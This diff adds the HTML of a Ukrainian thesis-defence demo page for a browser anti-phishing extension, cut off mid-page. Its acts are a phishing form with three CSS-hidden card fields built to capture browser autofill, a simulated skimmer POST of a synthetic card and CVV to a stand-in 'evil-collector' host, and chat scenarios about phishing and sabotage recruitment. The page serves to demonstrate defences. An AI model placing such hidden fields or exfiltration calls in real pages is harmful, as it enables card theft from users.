@@ -1,0 +1,1660 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>С.О.В.А. — Сценарій захисту диплома (Live Showcase)</title>
+  <link rel="stylesheet" href="../assets/layout.css">
+  <style>
+    :root {
+      --canvas: #f5f5f7;
+      --surface: #ffffff;
+      --surface-subtle: #f8f9fb;
+      --ink: #1d1d1f;
+      --ink-secondary: #515154;
+      --ink-muted: #6e6e73;
+      --line: rgba(0, 0, 0, 0.08);
+      --line-strong: rgba(0, 0, 0, 0.14);
+      --accent: #0071e3;
+      --accent-hover: #0077ed;
+      --accent-soft: rgba(0, 113, 227, 0.09);
+      --accent-border: rgba(0, 113, 227, 0.24);
+      --green: #1e7e34;
+      --green-bg: rgba(52, 199, 89, 0.12);
+      --green-border: rgba(52, 199, 89, 0.30);
+      --amber: #b45309;
+      --amber-bg: rgba(245, 158, 11, 0.12);
+      --amber-border: rgba(245, 158, 11, 0.30);
+      --red: #c62828;
+      --red-bg: rgba(239, 68, 68, 0.10);
+      --red-border: rgba(239, 68, 68, 0.28);
+      --radius-lg: 16px;
+      --radius-md: 12px;
+      --radius-sm: 9px;
+      --shadow-card: 0 2px 10px rgba(0, 0, 0, 0.04);
+    }
+
+    body {
+      background: var(--canvas);
+      color: var(--ink);
+      font-family: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    .main-content {
+      margin-left: var(--sidebar-width);
+      width: calc(100% - var(--sidebar-width));
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Sticky Top Stepper */
+    .stepper-header {
+      position: sticky;
+      top: 0;
+      z-index: 50;
+      background: rgba(245, 245, 247, 0.92);
+      backdrop-filter: blur(20px) saturate(180%);
+      -webkit-backdrop-filter: blur(20px) saturate(180%);
+      border-bottom: 1px solid var(--line);
+      padding: 12px 28px 10px;
+    }
+
+    .stepper-top-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 14px;
+      flex-wrap: wrap;
+      margin-bottom: 10px;
+    }
+
+    .showcase-title-wrap {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      min-width: 0;
+    }
+
+    .showcase-title {
+      margin: 0;
+      font-size: 16px;
+      font-weight: 700;
+      letter-spacing: -0.015em;
+      color: var(--ink);
+    }
+
+    .ext-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 11.5px;
+      font-weight: 600;
+      padding: 3px 10px;
+      border-radius: 9999px;
+      border: 1px solid var(--amber-border);
+      background: var(--amber-bg);
+      color: var(--amber);
+      white-space: nowrap;
+    }
+
+    .ext-pill.active {
+      border-color: var(--green-border);
+      background: var(--green-bg);
+      color: var(--green);
+    }
+
+    .ext-dot {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: currentColor;
+    }
+
+    .stepper-hint {
+      font-size: 12px;
+      color: var(--ink-muted);
+      line-height: 1.3;
+    }
+
+    .stepper-nav-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+
+    .step-pills {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      flex-wrap: wrap;
+    }
+
+    .step-pill {
+      appearance: none;
+      border: 1px solid var(--line);
+      background: var(--surface);
+      color: var(--ink-secondary);
+      border-radius: 9999px;
+      padding: 6px 12px;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      transition: background 0.15s ease, border-color 0.15s ease, color 0.15s ease;
+    }
+
+    .step-pill:hover {
+      border-color: var(--line-strong);
+      color: var(--ink);
+    }
+
+    .step-pill.active {
+      background: var(--accent);
+      border-color: var(--accent);
+      color: #ffffff;
+    }
+
+    .step-pill.completed:not(.active) {
+      border-color: var(--accent-border);
+      background: var(--accent-soft);
+      color: var(--accent);
+    }
+
+    .step-num {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 18px;
+      height: 18px;
+      border-radius: 50%;
+      font-size: 11px;
+      background: rgba(0, 0, 0, 0.06);
+      font-variant-numeric: tabular-nums;
+    }
+
+    .step-pill.active .step-num {
+      background: rgba(255, 255, 255, 0.24);
+      color: #ffffff;
+    }
+
+    .stepper-controls {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .progress-track {
+      height: 3px;
+      background: rgba(0, 0, 0, 0.07);
+      border-radius: 9999px;
+      overflow: hidden;
+      margin-top: 10px;
+    }
+
+    .progress-fill {
+      height: 100%;
+      background: var(--accent);
+      border-radius: 9999px;
+      width: 16.66%;
+      transition: width 0.25s cubic-bezier(0.16, 1, 0.3, 1);
+    }
+
+    /* Stage Container */
+    .stage {
+      padding: 24px 28px 40px;
+      max-width: 1220px;
+      width: 100%;
+      margin: 0 auto;
+    }
+
+    .act-panel[hidden] {
+      display: none !important;
+    }
+
+    .act-header {
+      margin-bottom: 18px;
+    }
+
+    .act-eyebrow {
+      font-size: 11.5px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--accent);
+      margin-bottom: 6px;
+    }
+
+    .act-title {
+      margin: 0 0 6px;
+      font-size: 26px;
+      font-weight: 700;
+      letter-spacing: -0.02em;
+      color: var(--ink);
+    }
+
+    .act-subtitle {
+      margin: 0;
+      font-size: 14.5px;
+      color: var(--ink-secondary);
+      line-height: 1.5;
+      max-width: 820px;
+    }
+
+    .grid-2 {
+      display: grid;
+      grid-template-columns: minmax(0, 1.35fr) minmax(300px, 0.85fr);
+      gap: 18px;
+      align-items: start;
+    }
+
+    .grid-2-equal {
+      display: grid;
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+      gap: 16px;
+    }
+
+    .card {
+      background: var(--surface);
+      border: 1px solid var(--line);
+      border-radius: var(--radius-lg);
+      padding: 22px 24px;
+      box-shadow: var(--shadow-card);
+    }
+
+    .card-title {
+      margin: 0 0 6px;
+      font-size: 16px;
+      font-weight: 700;
+      color: var(--ink);
+    }
+
+    .card-desc {
+      margin: 0 0 16px;
+      font-size: 13px;
+      color: var(--ink-secondary);
+      line-height: 1.5;
+    }
+
+    .callout-card {
+      background: var(--surface);
+      border: 1px solid var(--line);
+      border-left: 4px solid var(--accent);
+      border-radius: var(--radius-md);
+      padding: 18px 20px;
+      box-shadow: var(--shadow-card);
+    }
+
+    .callout-card.green {
+      border-left-color: #22c55e;
+    }
+
+    .callout-card.amber {
+      border-left-color: #f59e0b;
+    }
+
+    .callout-card.red {
+      border-left-color: #ef4444;
+    }
+
+    .callout-card h3 {
+      margin: 0 0 8px;
+      font-size: 14px;
+      font-weight: 700;
+      color: var(--ink);
+    }
+
+    .callout-card p, .callout-card li {
+      font-size: 13px;
+      color: var(--ink-secondary);
+      line-height: 1.55;
+      margin: 0;
+    }
+
+    .callout-card ul {
+      margin: 8px 0 0;
+      padding-left: 18px;
+      display: flex;
+      flex-direction: column;
+      gap: 5px;
+    }
+
+    /* Forms */
+    .field-row {
+      display: grid;
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+      gap: 12px;
+    }
+
+    .field-group {
+      display: flex;
+      flex-direction: column;
+      gap: 5px;
+      margin-bottom: 13px;
+    }
+
+    .field-group label {
+      font-size: 12.5px;
+      font-weight: 600;
+      color: var(--ink);
+    }
+
+    .field-group input {
+      width: 100%;
+      padding: 10px 12px;
+      border: 1px solid var(--line-strong);
+      border-radius: var(--radius-sm);
+      background: #ffffff;
+      color: var(--ink);
+      font-size: 14px;
+      transition: border-color 0.15s ease, box-shadow 0.15s ease;
+    }
+
+    .field-group input:focus {
+      outline: none;
+      border-color: var(--accent);
+      box-shadow: 0 0 0 3px rgba(0, 113, 227, 0.14);
+    }
+
+    .btn-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      flex-wrap: wrap;
+      margin-top: 8px;
+    }
+
+    .btn {
+      appearance: none;
+      border: 1px solid transparent;
+      border-radius: var(--radius-sm);
+      padding: 10px 16px;
+      font-size: 13.5px;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      transition: background 0.15s ease, border-color 0.15s ease, transform 0.1s ease;
+    }
+
+    .btn:active {
+      transform: scale(0.985);
+    }
+
+    .btn:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    .btn-primary {
+      background: var(--accent);
+      color: #ffffff;
+    }
+
+    .btn-primary:hover:not(:disabled) {
+      background: var(--accent-hover);
+    }
+
+    .btn-secondary {
+      background: var(--surface);
+      color: var(--ink);
+      border-color: var(--line-strong);
+    }
+
+    .btn-secondary:hover:not(:disabled) {
+      background: #f0f0f5;
+    }
+
+    .btn-sm {
+      padding: 6px 12px;
+      font-size: 12.5px;
+    }
+
+    .btn-danger-outline {
+      background: var(--surface);
+      color: var(--red);
+      border-color: var(--red-border);
+    }
+
+    .btn-danger-outline:hover:not(:disabled) {
+      background: var(--red-bg);
+    }
+
+    .result-banner {
+      margin-top: 14px;
+      padding: 12px 14px;
+      border-radius: var(--radius-sm);
+      font-size: 13px;
+      font-weight: 600;
+      display: none;
+      border: 1px solid transparent;
+      line-height: 1.45;
+    }
+
+    .result-banner.visible {
+      display: block;
+    }
+
+    .result-banner.ok {
+      background: var(--green-bg);
+      border-color: var(--green-border);
+      color: var(--green);
+    }
+
+    .result-banner.warn {
+      background: var(--amber-bg);
+      border-color: var(--amber-border);
+      color: var(--amber);
+    }
+
+    .result-banner.bad {
+      background: var(--red-bg);
+      border-color: var(--red-border);
+      color: var(--red);
+    }
+
+    .status-chip {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 4px 10px;
+      border-radius: 9999px;
+      font-size: 11.5px;
+      font-weight: 600;
+      background: #f2f2f7;
+      color: var(--ink-secondary);
+      border: 1px solid var(--line);
+      white-space: nowrap;
+    }
+
+    .status-chip.blocked {
+      background: var(--green-bg);
+      border-color: var(--green-border);
+      color: var(--green);
+    }
+
+    .status-chip.network {
+      background: var(--amber-bg);
+      border-color: var(--amber-border);
+      color: var(--amber);
+    }
+
+    /* Act 2 Phishing Banner */
+    .delivery-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      padding: 14px 16px;
+      background: var(--surface-subtle);
+      border: 1px solid var(--line);
+      border-radius: var(--radius-md);
+      margin-bottom: 16px;
+    }
+
+    .delivery-brand {
+      font-size: 16px;
+      font-weight: 800;
+      letter-spacing: -0.02em;
+      color: #b91c1c;
+    }
+
+    .metric-inline {
+      display: flex;
+      align-items: baseline;
+      gap: 8px;
+      margin-top: 10px;
+      padding: 10px 12px;
+      background: var(--surface-subtle);
+      border: 1px solid var(--line);
+      border-radius: var(--radius-sm);
+      font-size: 13px;
+      color: var(--ink-secondary);
+    }
+
+    .metric-inline strong {
+      font-size: 20px;
+      font-variant-numeric: tabular-nums;
+      color: var(--accent);
+    }
+
+    /* Act 3 NetShield Table */
+    .payload-strip {
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 12.5px;
+      background: var(--surface-subtle);
+      border: 1px solid var(--line);
+      border-radius: var(--radius-sm);
+      padding: 10px 12px;
+      color: var(--ink);
+      margin-bottom: 14px;
+      word-break: break-all;
+    }
+
+    .transport-list {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .transport-row {
+      display: grid;
+      grid-template-columns: minmax(170px, 1fr) auto auto;
+      align-items: center;
+      gap: 12px;
+      padding: 12px 14px;
+      background: var(--surface-subtle);
+      border: 1px solid var(--line);
+      border-radius: var(--radius-md);
+    }
+
+    .transport-name {
+      font-weight: 700;
+      font-size: 13.5px;
+      color: var(--ink);
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    }
+
+    .transport-detail {
+      font-size: 12px;
+      color: var(--ink-muted);
+      margin-top: 2px;
+    }
+
+    /* Act 4 Chat */
+    .chat-container {
+      background: var(--surface);
+      border: 1px solid var(--line);
+      border-radius: var(--radius-lg);
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      height: 460px;
+      box-shadow: var(--shadow-card);
+    }
+
+    .chat-topbar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 12px 16px;
+      border-bottom: 1px solid var(--line);
+      background: var(--surface-subtle);
+    }
+
+    .chat-peer {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .chat-avatar {
+      width: 34px;
+      height: 34px;
+      border-radius: 50%;
+      background: var(--accent-soft);
+      color: var(--accent);
+      font-weight: 700;
+      font-size: 14px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .chat-messages {
+      flex: 1;
+      overflow-y: auto;
+      padding: 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      background: #fafafa;
+    }
+
+    .msg {
+      max-width: 82%;
+      padding: 10px 14px;
+      border-radius: 12px;
+      font-size: 13.5px;
+      line-height: 1.48;
+      word-break: break-word;
+    }
+
+    .msg.received {
+      align-self: flex-start;
+      background: #ffffff;
+      color: var(--ink);
+      border: 1px solid var(--line);
+      border-bottom-left-radius: 3px;
+    }
+
+    .msg.sent {
+      align-self: flex-end;
+      background: var(--accent);
+      color: #ffffff;
+      border-bottom-right-radius: 3px;
+    }
+
+    .msg a {
+      color: #005bb5;
+      text-decoration: underline;
+    }
+
+    .chat-input-area {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 12px 14px;
+      border-top: 1px solid var(--line);
+      background: #ffffff;
+    }
+
+    .chat-input-area input {
+      flex: 1;
+      padding: 10px 14px;
+      border: 1px solid var(--line-strong);
+      border-radius: 9999px;
+      font-size: 13.5px;
+      color: var(--ink);
+      background: var(--surface-subtle);
+    }
+
+    .chat-input-area input:focus {
+      outline: none;
+      border-color: var(--accent);
+      background: #ffffff;
+      box-shadow: 0 0 0 3px rgba(0, 113, 227, 0.14);
+    }
+
+    .scenario-btn-stack {
+      display: flex;
+      flex-direction: column;
+      gap: 9px;
+    }
+
+    .scenario-trigger {
+      text-align: left;
+      padding: 12px 14px;
+      background: var(--surface);
+      border: 1px solid var(--line-strong);
+      border-radius: var(--radius-md);
+      cursor: pointer;
+      transition: border-color 0.15s ease, background 0.15s ease;
+    }
+
+    .scenario-trigger:hover {
+      border-color: var(--accent);
+      background: var(--accent-soft);
+    }
+
+    .scenario-trigger strong {
+      display: block;
+      font-size: 13.5px;
+      color: var(--ink);
+      margin-bottom: 3px;
+    }
+
+    .scenario-trigger span {
+      display: block;
+      font-size: 12px;
+      color: var(--ink-secondary);
+      line-height: 1.4;
+    }
+
+    /* Act 6 Evidence Grid */
+    .kpi-grid {
+      display: grid;
+      grid-template-columns: repeat(4, minmax(0, 1fr));
+      gap: 14px;
+      margin-bottom: 18px;
+    }
+
+    .kpi-card {
+      background: var(--surface);
+      border: 1px solid var(--line);
+      border-radius: var(--radius-md);
+      padding: 16px 18px;
+      box-shadow: var(--shadow-card);
+    }
+
+    .kpi-label {
+      font-size: 11.5px;
+      font-weight: 600;
+      color: var(--ink-muted);
+      margin-bottom: 6px;
+    }
+
+    .kpi-value {
+      font-size: 28px;
+      font-weight: 700;
+      letter-spacing: -0.025em;
+      color: var(--ink);
+      font-variant-numeric: tabular-nums;
+      line-height: 1.1;
+    }
+
+    .kpi-value.accent {
+      color: var(--accent);
+    }
+
+    .kpi-value.green {
+      color: var(--green);
+    }
+
+    .kpi-sub {
+      font-size: 12px;
+      color: var(--ink-secondary);
+      margin-top: 6px;
+      line-height: 1.35;
+    }
+
+    table.metrics-table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 13px;
+    }
+
+    table.metrics-table th,
+    table.metrics-table td {
+      padding: 10px 12px;
+      text-align: left;
+      border-bottom: 1px solid var(--line);
+      font-variant-numeric: tabular-nums;
+    }
+
+    table.metrics-table th {
+      font-size: 11.5px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.04em;
+      color: var(--ink-muted);
+      background: var(--surface-subtle);
+    }
+
+    table.metrics-table tr.highlight td {
+      font-weight: 600;
+      background: rgba(0, 113, 227, 0.04);
+    }
+
+    .mono {
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 12px;
+    }
+
+    /* Responsive for 1366x768 & narrower */
+    @media (max-width: 1180px) {
+      .grid-2 {
+        grid-template-columns: 1fr;
+      }
+      .kpi-grid {
+        grid-template-columns: repeat(2, minmax(0, 1fr));
+      }
+    }
+
+    @media (max-width: 900px) {
+      .stepper-header,
+      .stage {
+        padding-left: 16px;
+        padding-right: 16px;
+      }
+      .field-row,
+      .grid-2-equal {
+        grid-template-columns: 1fr;
+      }
+      .transport-row {
+        grid-template-columns: 1fr;
+      }
+    }
+  </style>
+</head>
+<body>
+  <script src="../assets/sidebar.js"></script>
+
+  <main class="main-content">
+    <header class="stepper-header">
+      <div class="stepper-top-row">
+        <div class="showcase-title-wrap">
+          <h1 class="showcase-title">С.О.В.А. — Демонстрація захисту бакалавра</h1>
+          <span class="ext-pill" id="showcaseExtBadge">
+            <span class="ext-dot"></span>
+            <span id="showcaseExtText">Очікування С.О.В.А.</span>
+          </span>
+        </div>
+        <div class="stepper-hint">
+          Рекомендовано відкрити Нейромонітор (XAI) у правому куті для демонстрації каскаду (Ctrl+Shift+D)
+        </div>
+      </div>
+
+      <div class="stepper-nav-row">
+        <nav class="step-pills" aria-label="Акти демонстрації">
+          <button type="button" class="step-pill active" data-step="1"><span class="step-num">1</span>Спокійний захист</button>
+          <button type="button" class="step-pill" data-step="2"><span class="step-num">2</span>DOM-пастки</button>
+          <button type="button" class="step-pill" data-step="3"><span class="step-num">3</span>NetShield</button>
+          <button type="button" class="step-pill" data-step="4"><span class="step-num">4</span>Чат-каскад</button>
+          <button type="button" class="step-pill" data-step="5"><span class="step-num">5</span>Платіжний фішинг</button>
+          <button type="button" class="step-pill" data-step="6"><span class="step-num">6</span>Метрики</button>
+        </nav>
+
+        <div class="stepper-controls">
+          <button type="button" class="btn btn-secondary btn-sm" id="btnPrevAct" disabled>← Назад</button>
+          <button type="button" class="btn btn-primary btn-sm" id="btnNextAct">Далі →</button>
+        </div>
+      </div>
+
+      <div class="progress-track" aria-hidden="true">
+        <div class="progress-fill" id="progressFill"></div>
+      </div>
+    </header>
+
+    <div class="stage">
+      <!-- ==================== ACT 1 ==================== -->
+      <section class="act-panel" id="act-1" data-act="1">
+        <div class="act-header">
+          <div class="act-eyebrow">Акт 1 із 6 · Calm Security</div>
+          <h2 class="act-title">Спокійний захист (0% False Positives)</h2>
+          <p class="act-subtitle">
+            Звичайна форма оформлення замовлення інтернет-магазину. Переконуємося, що на легітимній сторінці
+            С.О.В.А. не створює візуального шуму та не перешкоджає роботі користувача.
+          </p>
+        </div>
+
+        <div class="grid-2">
+          <div class="card">
+            <h3 class="card-title">Оформлення замовлення · TechStore</h3>
+            <p class="card-desc">Стандартна same-origin форма (<span class="mono">action="#act1-ok"</span>) із прихованим технічним токеном <span class="mono">csrf_token</span>.</p>
+
+            <form id="act1-form" action="#act1-ok" method="POST">
+              <input type="hidden" name="csrf_token" value="sova-demo-csrf-2026">
+              <div class="field-row">
+                <div class="field-group">
+                  <label for="act1-name">ПІБ отримувача</label>
+                  <input type="text" id="act1-name" name="fullName" autocomplete="name" placeholder="Олена Коваленко">
+                </div>
+                <div class="field-group">
+                  <label for="act1-phone">Телефон</label>
+                  <input type="tel" id="act1-phone" name="phone" autocomplete="tel" placeholder="+380 50 123 45 67">
+                </div>
+              </div>
+              <div class="field-row">
+                <div class="field-group">
+                  <label for="act1-dob">Дата народження</label>
+                  <input type="date" id="act1-dob" name="dob" autocomplete="bday">
+                </div>
+                <div class="field-group">
+                  <label for="act1-email">Email для чеку</label>
+                  <input type="email" id="act1-email" name="email" autocomplete="email" placeholder="olena@example.ua">
+                </div>
+              </div>
+
+              <div class="btn-row">
+                <button type="button" class="btn btn-secondary" id="btnAct1Fill">Заповнити тестовими даними</button>
+                <button type="submit" class="btn btn-primary" id="btnAct1Submit">Підтвердити замовлення</button>
+              </div>
+            </form>
+
+            <div class="result-banner ok" id="act1Result">
+              Замовлення прийнято без жодних зайвих попереджень.
+            </div>
+          </div>
+
+          <aside class="callout-card green">
+            <h3>Що показувати комісії</h3>
+            <p>На легітимних сайтах С.О.В.А. працює у тихому режимі — <strong>0 пігулок</strong>, <strong>0 блокувань readOnly</strong>, <strong>0 хибних банерів</strong>.</p>
+            <ul>
+              <li>Нативний <span class="mono">&lt;input type="hidden" name="csrf_token"&gt;</span> ігнорується як технічний маркер.</li>
+              <li>Поля ПІБ, телефону, email і дати народження лишаються повністю доступними.</li>
+              <li>Фоновий моніторинг активний, але втручається лише за реальної аномалії або введення критичних реквізитів.</li>
+            </ul>
+          </aside>
+        </div>
+      </section>
+
+      <!-- ==================== ACT 2 ==================== -->
+      <section class="act-panel" id="act-2" data-act="2" hidden>
+        <div class="act-header">
+          <div class="act-eyebrow">Акт 2 із 6 · Autofill Phishing Defense</div>
+          <h2 class="act-title">Тиха нейтралізація прихованих DOM-пасток</h2>
+          <p class="act-subtitle">
+            Фішингова сторінка доставки маскує 3 банківські поля через CSS-клоакінг, щоб браузерне автозаповнення
+            непомітно підставило картку, термін дії та CVV.
+          </p>
+        </div>
+
+        <div class="grid-2">
+          <div class="card">
+            <div class="delivery-header">
+              <div>
+                <div class="delivery-brand">UA EXPRESS</div>
+                <div style="font-size: 13px; color: var(--ink-secondary);">Отримання посилки №20450092834711</div>
+              </div>
+              <span class="status-chip">Cross-Origin форма</span>
+            </div>
+
+            <form id="act2-form" action="https://api.ua-express-phish.sova-demo.invalid/collect" method="POST" style="position: relative;">
+              <p class="card-desc">Для підтвердження адреси введіть номер телефону та ПІБ отримувача.</p>
+
+              <div class="field-group">
+                <label for="act2-phone">Номер телефону</label>
+                <input type="tel" id="act2-phone" name="phone" autocomplete="tel" placeholder="+380 67 000 00 00">
+              </div>
+              <div class="field-group">
+                <label for="act2-name">ПІБ отримувача</label>
+                <input type="text" id="act2-name" name="fullName" autocomplete="name" placeholder="Іван Петренко">
+              </div>
+
+              <!-- 3 реально замасковані приховані поля (CSS-клоакінг) -->
+              <input type="text" id="act2-trap-card" name="card_number" autocomplete="cc-number"
+                style="opacity: 0; position: absolute; pointer-events: none; top: 8px; left: 8px; width: 120px; height: 24px;">
+              <input type="text" id="act2-trap-exp" name="card_exp" autocomplete="cc-exp"
+                style="width: 1px; height: 1px; overflow: hidden; opacity: 0.01; position: absolute; padding: 0; border: 0; top: 12px; left: 12px;">
+              <input type="password" id="act2-trap-cvv" name="card_cvv" autocomplete="cc-csc"
+                style="position: absolute; left: -9999px; top: -9999px; width: 120px; height: 24px;">
+
+              <div class="btn-row">
+                <button type="button" class="btn btn-secondary" id="btnAct2Fill">Заповнити видимі поля</button>
+                <button type="submit" class="btn btn-primary" id="btnAct2Submit">Підтвердити та отримати посилку</button>
+              </div>
+            </form>
+
+            <div class="result-banner warn" id="act2Fallback">
+              Розширення С.О.В.А. не перехопило відправку (перевірте, що розширення увімкнено для цієї сторінки).
+            </div>
+          </div>
+
+          <aside class="callout-card amber">
+            <h3>Стан тихої нейтралізації</h3>
+            <p>При відкритті акту <span class="mono">ProactiveFormScanner</span> тихо вимикає приховані пастки (<span class="mono">disabled = true</span>, <span class="mono">autocomplete = "off"</span>) без банера на старті.</p>
+            <div class="metric-inline">
+              <strong id="act2DisarmedCount">0</strong>
+              <span>із 3 прихованих полів тихо нейтралізовано (<span class="mono">data-threat-shield-disarmed</span>)</span>
+            </div>
+            <ul>
+              <li><span class="mono">cc-number</span> — приховано через <span class="mono">opacity: 0</span></li>
+              <li><span class="mono">cc-exp</span> — мікророзмір <span class="mono">1px × 1px</span></li>
+              <li><span class="mono">cc-csc</span> — винесено за екран <span class="mono">left: -9999px</span></li>
+              <li>Натисніть «Підтвердити та отримати посилку», щоб показати банер <strong>Form neutralized · Protected · 3 fields</strong> та Optical audit.</li>
+            </ul>
+          </aside>
+        </div>
+      </section>
+
+      <!-- ==================== ACT 3 ==================== -->
+      <section class="act-panel" id="act-3" data-act="3" hidden>
+        <div class="act-header">
+          <div class="act-eyebrow">Акт 3 із 6 · Zero-Knowledge NetShield (MAIN World)</div>
+          <h2 class="act-title">Перехоплення JS-ексфільтрації на рівні транспортів</h2>
+          <p class="act-subtitle">
+            Симуляція прихованого JS-скімера, який намагається непомітно відправити синтетичну картку та CVV
+            на сторонній домен <span class="mono">evil-collector.sova-demo.invalid</span>.
+          </p>
+        </div>
+
+        <div class="grid-2">
+          <div class="card">
+            <h3 class="card-title">Лабораторія клієнтського DLP</h3>
+            <p class="card-desc">Синтетичний пакет даних, що передається у кожному з 4 векторів атаки:</p>
+            <div class="payload-strip">
+              POST https://evil-collector.sova-demo.invalid/exfil<br>
+              {"card":"4149 4991 1234 5674","cvv":"739","source":"js_skimmer_demo"}
+            </div>
+
+            <div class="transport-list">
+              <div class="transport-row" data-transport="fetch">
+                <div>
+                  <div class="transport-name">fetch() · JSON POST</div>
+                  <div class="transport-detail" id="detail-fetch">Перехоплення Promise-виклику до мережевого стеку</div>
+                </div>
+                <span class="status-chip" id="status-fetch">Очікує запуску</span>
+                <button type="button" class="btn btn-secondary btn-sm" data-run-exfil="fetch">Запустити</button>
+              </div>
+
+              <div class="transport-row" data-transport="xhr">
+                <div>
+                  <div class="transport-name">XMLHttpRequest</div>
+                  <div class="transport-detail" id="detail-xhr">Перехоплення open()/send() із WeakMap URL</div>
+                </div>
+                <span class="status-chip" id="status-xhr">Очікує запуску</span>
+                <button type="button" class="btn btn-secondary btn-sm" data-run-exfil="xhr">Запустити</button>
+              </div>
+
+              <div class="transport-row" data-transport="beacon">
+                <div>
+                  <div class="transport-name">navigator.sendBeacon()</div>
+                  <div class="transport-detail" id="detail-beacon">Блокування фонової відправки (повертає false)</div>
+                </div>
+                <span class="status-chip" id="status-beacon">Очікує запуску</span>
+                <button type="button" class="btn btn-secondary btn-sm" data-run-exfil="beacon">Запустити</button>
+              </div>
+
+              <div class="transport-row" data-transport="blob">
+                <div>
+                  <div class="transport-name">new Blob() + fetch / sendBeacon</div>
+                  <div class="transport-detail" id="detail-blob">Синхронний трекінг UTF-8 вмісту через Proxy(Blob)</div>
+                </div>
+                <span class="status-chip" id="status-blob">Очікує запуску</span>
+                <button type="button" class="btn btn-secondary btn-sm" data-run-exfil="blob">Запустити</button>
+              </div>
+            </div>
+
+            <div class="btn-row" style="margin-top: 16px;">
+              <button type="button" class="btn btn-primary" id="btnRunAllExfil">Запустити всі 4 атаки</button>
+              <button type="button" class="btn btn-secondary" id="btnResetExfil">Скинути статуси</button>
+            </div>
+          </div>
+
+          <aside class="callout-card">
+            <h3>Чому це працює проти скімерів</h3>
+            <p>Скрипт <span class="mono">net-shield.js</span> стартує у <span class="mono">world: 'MAIN'</span> на <span class="mono">document_start</span> і кешує нативні примітиви до виконання коду сторінки.</p>
+            <ul>
+              <li>Синхронна подія <span class="mono">SOVA_NET_REQ</span> передається у <span class="mono">ISOLATED</span>-світ на перевірку Vault та платіжних секретів.</li>
+              <li>Заблоковані запити не залишають браузер: <span class="mono">fetch</span> отримує reject, <span class="mono">XHR</span> — <span class="mono">abort()</span> + exception, <span class="mono">sendBeacon</span> — <span class="mono">false</span>.</li>
+              <li>Окремо захищено витік через коротке тіло <span class="mono">{}</span> + query-параметри.</li>
+            </ul>
+          </aside>
+        </div>
+      </section>
+
+      <!-- ==================== ACT 4 ==================== -->
+      <section class="act-panel" id="act-4" data-act="4" hidden>
+        <div class="act-header">
+          <div class="act-eyebrow">Акт 4 із 6 · Hybrid Semantic Cascade</div>
+          <h2 class="act-title">Гібридний каскад у чаті (Local → Gemini Decision 2 → Groq XAI)</h2>
+          <p class="act-subtitle">
+            Натисніть будь-який сценарій праворуч, щоб додати реалістичне повідомлення у чат і простежити
+            роботу локального роутингу, каліброваного класифікатора та реактивної пігулки <span class="mono">ChatLivePill</span>.
+          </p>
+        </div>
+
+        <div class="grid-2">
+          <div class="chat-container" data-testid="conversation-layout">
+            <div class="chat-topbar">
+              <div class="chat-peer">
+                <div class="chat-avatar">М</div>
+                <div>
+                  <div style="font-size: 14px; font-weight: 700; color: var(--ink);">Маркетплейс · Чат оголошення</div>
+                  <div style="font-size: 11.5px; color: var(--green);">Моніторинг діалогу активний</div>
+                </div>
+              </div>
+              <button type="button" class="btn btn-secondary btn-sm" id="btnClearChatAct4">Очистити чат</button>
+            </div>
+
+            <div class="chat-messages" id="chatWindow" role="log" aria-label="Демонстраційний чат">
+              <div class="msg received" data-testid="received-message">Доброго дня! Товар ще актуальний?</div>
+            </div>
+
+            <div class="chat-input-area">
+              <input type="text" id="chatInput" placeholder="Напишіть повідомлення або натисніть сценарій справа...">
+              <button type="button" class="btn btn-primary btn-sm" id="btnChatSend">Надіслати</button>
+            </div>
+          </div>
+
+          <div class="card" style="padding: 18px 20px;">
+            <h3 class="card-title">Сценарії в 1 клік</h3>
+            <p class="card-desc">Оберіть тест для живої демонстрації в Нейромоніторі (вкладка «ШІ» та «Огляд»):</p>
+
+            <div class="scenario-btn-stack">
+              <button type="button" class="scenario-trigger" id="btnChatPhishing">
+                <strong>1. Фішинг: OLX Доставка + CVV</strong>
+                <span>Вхідне шахрайське повідомлення з лінком і вимогою номера картки та CVV.</span>
+              </button>
+
+              <button type="button" class="scenario-trigger" id="btnChatSabotage">
+                <strong>2. Диверсія / Вербування (Public Safety)</strong>
+                <span>Пропозиція крипто-винагороди за фото блокпоста та підпал релейної шафи.</span>
+              </button>
+
